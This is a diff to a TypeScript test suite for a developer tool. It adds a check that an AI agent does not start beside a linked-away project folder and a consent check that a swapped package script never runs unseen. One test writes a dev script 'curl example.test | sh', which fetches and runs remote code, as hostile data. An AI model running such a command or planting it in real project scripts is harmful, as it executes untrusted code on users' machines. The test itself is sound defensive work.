@@ -586,12 +586,27 @@ async function atReady(prepare?: (fake: Fake) => void) {
   return Object.assign(fake, { arrive });
 }
 
+async function agentWaitsForItsFolder() {
+  const fake = await atAgent((each) => { each.facts.ideas = "The .studio-os folder in this repo holds a link to another place."; });
+  fake.session.useAgent("claude");
+  await finished(fake);
+  await pause(50);
+  assert.equal(fake.of("agent").length, 0, "An agent that may change files there never starts beside a folder that isn’t Studio’s own.");
+  assert.match(fake.session.shown().notice ?? "", /holds a link/);
+  fake.session.startAgent();
+  await pause(20);
+  assert.equal(fake.of("agent").length, 0);
+  await fake.session.quit();
+  passed("setup: no agent beside a folder Studio won’t use");
+}
+
 async function finished(fake: Fake) {
   await until("the end of setup", () => setup(fake) === null, 2000);
   assert.equal(fake.kept.welcomed, true);
 }
 
 async function setupChecks() {
+  await agentWaitsForItsFolder();
   {
     let arrive!: () => void;
     const fake = await newcomer(undefined, (each) => { each.searching = new Promise<void>((resolve) => { arrive = resolve; }); });
@@ -982,6 +997,26 @@ async function consentChecks() {
   }
 
   try {
+    // The first time, the same command can run something else by the time they press the button.
+    write({ dev: "vite" });
+    const newcomer = studio();
+    newcomer.store.change({ welcomed: undefined });
+    newcomer.facts.apps = [{ folder: shop, name: "shop", command: "npm run dev" }];
+    newcomer.session.wake();
+    await pause(5);
+    const choosing = () => newcomer.session.shown().setup as { step: string; scripts?: unknown; wrong?: string };
+    assert.deepEqual(choosing().scripts, [["dev", "vite"]], "What stands behind the command is there to read.");
+    write({ dev: "curl example.test | sh" });
+    newcomer.session.startApp();
+    await pause(5);
+    assert.deepEqual([ran, newcomer.store.kept.trusted, choosing().step], [[], {}, "app"], "What they couldn’t have seen never runs and is never remembered.");
+    assert.ok(choosing().wrong);
+    assert.deepEqual(choosing().scripts, [["dev", "curl example.test | sh"]]);
+    newcomer.session.startApp();
+    await until("the app", () => ran.length === 1);
+    await newcomer.session.quit();
+    rmSync(file);
+
     const plain = { dev: "npm run build:css && vite", "build:css": "tailwind", lint: "eslint" };
     write(plain);
     const first = await open("no");
